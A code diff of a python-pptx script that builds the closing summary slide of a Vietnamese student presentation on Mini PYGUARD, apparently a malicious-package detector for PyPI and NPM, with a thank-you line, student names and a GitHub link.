+        ("Tái lập trọn vẹn lõi PYGUARD", "AST Alias Extractor, bộ ba (Action, Object, Intention), PrefixSpan Algorithm 1 và Dual FAISS 3072 chiều + RAG."),
+        ("Vượt trội với 5 lớp phòng thủ mở rộng", "Vá toàn bộ 5 điểm yếu bài báo gốc: Điểm mù Supply-Chain, Prompt Injection, Split-Payload xuyên file, NPM Adapter và Tự học --learn."),
+        ("Sẵn sàng ứng dụng thực tế", "Đạt 100% độ chính xác (0 FP / 0 FN) trên 13 mẫu chuẩn và 7 gói PyPI/NPM; mã nguồn công khai trên GitHub."),
+    ]
+
+    cy = Inches(2.0)
+    for head, desc in summary_points:
+        box = s15.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, Inches(0.9), cy, Inches(11.5), Inches(1.05))
+        box.adjustments[0] = 0.08
+        box.fill.solid()
+        box.fill.fore_color.rgb = RGBColor(30, 41, 59)
+        box.line.color.rgb = RGBColor(51, 65, 85)
+
+        tb = s15.shapes.add_textbox(Inches(1.15), cy + Inches(0.14), Inches(11.0), Inches(0.8))
+        tb.text_frame.word_wrap = True
+        p = tb.text_frame.paragraphs[0]
+        r1 = p.add_run()
+        r1.text = f"✓  {head}: "
+        r1.font.name = FONT_MAIN
+        r1.font.size = Pt(15)
+        r1.font.bold = True
+        r1.font.color.rgb = ACCENT_CYAN
+        r2 = p.add_run()
+        r2.text = desc
+        r2.font.name = FONT_MAIN
+        r2.font.size = Pt(14)
+        r2.font.color.rgb = WHITE
+        cy += Inches(1.22)
+
+    thanks = s15.shapes.add_textbox(Inches(0.9), Inches(5.85), Inches(11.5), Inches(1.1))
+    thanks.text_frame.word_wrap = True
+    tp1 = thanks.text_frame.paragraphs[0]
+    tp1.text = "Cảm ơn Thầy Nghi Hoàng Khoa và các bạn đã lắng nghe!"
+    tp1.alignment = PP_ALIGN.CENTER
+    tp1.font.name = FONT_MAIN
+    tp1.font.size = Pt(20)
+    tp1.font.bold = True
+    tp1.font.color.rgb = WHITE
+
+    tp2 = thanks.text_frame.add_paragraph()
+    tp2.space_before = Pt(6)
+    tp2.text = "24521661 Lương Hoàng Thiện  •  24520484 Nguyễn Tuấn Hiệp  •  github.com/lht8787/mini-pyguard"
+    tp2.alignment = PP_ALIGN.CENTER
+    tp2.font.name = FONT_MAIN
+    tp2.font.size = Pt(13)
+    tp2.font.color.rgb = RGBColor(148, 163, 184)
+
+    out_path = "Mini_PYGUARD_Presentation.pptx"
+    prs.save(out_path)
+    print(f"[SUCCESS] Generated {out_path} ({TOTAL_SLIDES} slides, 100% native editable shapes)")
 
 
 if __name__ == "__main__":
-    create_presentation()
+    build_presentation()
